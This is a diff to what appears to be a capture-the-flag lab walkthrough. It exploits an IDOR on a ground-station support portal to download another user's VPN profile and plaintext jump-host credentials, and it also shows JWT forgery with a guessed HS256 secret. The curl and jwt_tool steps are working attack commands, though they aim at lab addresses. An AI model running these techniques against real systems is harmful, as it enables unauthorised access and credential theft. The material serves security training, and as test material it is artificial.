@@ -135,9 +135,10 @@ and pull the VPN package out of a ticket that is not yours.
 
 ## Objective
 
-Register a normal account on the Ground Station Operations Portal, then recover
-`groundnet-access.zip` — a file attached to a support ticket that does **not** belong to you —
-via an Insecure Direct Object Reference (IDOR).
+Register a normal account on the Ground Station Operations Portal, then recover the VPN
+handover on a support ticket that does **not** belong to you, via an Insecure Direct Object
+Reference (IDOR). The handover is two plain-text files, not an archive: a notes file whose
+body names a second URL, which you fetch next.
 
 ---
 
@@ -171,8 +172,8 @@ curl -s -c cookies.txt -b cookies.txt -d 'username=attacker1&password=Attacker#1
 ```
 
 Both print `HTTP 302` (a successful redirect to the dashboard). Then confirm the cookie jar
-actually got a session — this is the check that would have caught the failure below *before*
-it turned into a confusing unzip error:
+actually got a session — this is the check that catches a bad login *before* step 4 downloads
+the wrong thing and you spend time puzzling over it there instead:
 
 ```bash
 grep -q '	session	' cookies.txt && echo "session cookie present — logged in" \
@@ -204,49 +205,51 @@ are logged in as *somebody*:
 curl -s -b cookies.txt http://172.28.0.20:8090/tickets/1000
 ```
 
-Ticket **1000** belongs to the `ops-admin` account and is a VPN-provisioning ticket with an
-attachment. The UI would never show it to you; the route serves it anyway.
+Ticket **1000** belongs to the `ops-admin` account and is a VPN-provisioning ticket with a
+notes attachment. The UI would never show it to you; the route serves it anyway.
 
-### 4. Pull the attachment
+### 4. Pull the notes attachment, then the file it names
 
-```bash
-curl -s -b cookies.txt http://172.28.0.20:8090/tickets/1000/attachment -o groundnet-access.zip
-file groundnet-access.zip
-```
-
-**Always run `file` before `unzip`.** It should say exactly this:
-
-```
-groundnet-access.zip: Zip archive data, at least v2.0 to extract, compression method=deflate
-```
-
-If it instead says `HTML document text` (or `cat groundnet-access.zip` shows a page with
-`Redirecting... <a href="/login">`), the download isn't the zip at all — it's the portal's
-login-redirect page, because `cookies.txt` doesn't hold a valid session. Go back to step 1:
-log in again with the *same* username/password you registered with, re-check the
-`grep session cookies.txt` test, and only then re-run this step.
-
-Once `file` confirms it's a real zip:
+There is no archive here on purpose — every hop is plain text, so you can `cat` each one and
+see exactly what you got instead of trusting an opaque binary blob:
 
 ```bash
-unzip -o groundnet-access.zip
-```
-```
-Archive:  groundnet-access.zip
-  inflating: groundnet-access.ovpn
-  inflating: notes.txt
-```
-
-```bash
+curl -s -b cookies.txt http://172.28.0.20:8090/tickets/1000/attachment -o notes.txt
+file notes.txt
 cat notes.txt
 ```
+
+It should say `ASCII text`, and the body looks like this:
+
 ```
-Pivot box: ops_svc / Apogee#2027!
+Ground network access - handover notes
+
+VPN profile is a second attachment on this same ticket - fetch it next, same session:
+  /tickets/1000/attachment/groundnet-access.ovpn
+
+Pivot box:  ops_svc / Apogee#2027!
 Reachable from inside groundnet once the tunnel is up.
 ```
 
+If `file` instead says `HTML document text`, or `cat` shows a page with
+`Redirecting... <a href="/login">` rather than the notes above, that's the portal's
+login-redirect page, not the real file — `cookies.txt` doesn't hold a valid session. Go back to
+step 1: log in again with the *same* username/password you registered with, re-check the
+`grep session cookies.txt` test, and only then re-run this step.
+
+Once `notes.txt` reads correctly, pull the second file it named (same cookie jar, same
+session — this is still the IDOR, just a second hop of it):
+
+```bash
+curl -s -b cookies.txt \
+  http://172.28.0.20:8090/tickets/1000/attachment/groundnet-access.ovpn \
+  -o groundnet-access.ovpn
+file groundnet-access.ovpn      # ASCII text — again, nothing binary to go wrong
+head -5 groundnet-access.ovpn
+```
+
 `groundnet-access.ovpn` is a working OpenVPN client profile (embedded CA/cert/key,
-`remote 172.28.0.30 1194 udp`). `notes.txt` gives you the jump-host credentials. You will find
+`remote 172.28.0.30 1194 udp`). `notes.txt` gave you the jump-host credentials. You will find
 the jump-host's address yourself once you are inside `groundnet` (next guide).
 
 ---
@@ -264,17 +267,17 @@ jwt_tool "$(awk '/session/{print $7}' cookies.txt)"
 jwt_tool "$(awk '/session/{print $7}' cookies.txt)" -S hs256 -p 'changeme' -T   # tamper role=admin
 ```
 
-Set that cookie and `/admin` opens. **But `/admin` neither serves nor links
-`groundnet-access.zip`.** The VPN package is reachable *only* through the IDOR on ticket 1000,
-with any valid session. The lesson: a partial win (admin panel) is not the objective — keep
-enumerating.
+Set that cookie and `/admin` opens. **But `/admin` neither serves nor links either handover
+file.** They're reachable *only* through the IDOR on ticket 1000, with any valid session. The
+lesson: a partial win (admin panel) is not the objective — keep enumerating.
 
 ---
 
 ## Vulnerability
 
-- **IDOR (primary):** `GET /tickets/<id>` and `/tickets/<id>/attachment` authorize on
-  *authentication*, never on *ownership*. Sequential IDs make enumeration trivial.
+- **IDOR (primary):** `GET /tickets/<id>`, `/tickets/<id>/attachment`, and
+  `/tickets/<id>/attachment/<file>` all authorize on *authentication*, never on *ownership*.
+  Sequential IDs make enumeration trivial.
 - **Secrets in a ticket:** a working VPN profile and plaintext jump-host credentials sitting in
   a support attachment.
 - **Weak JWT (secondary):** HS256 with a guessable secret lets anyone mint an admin session.
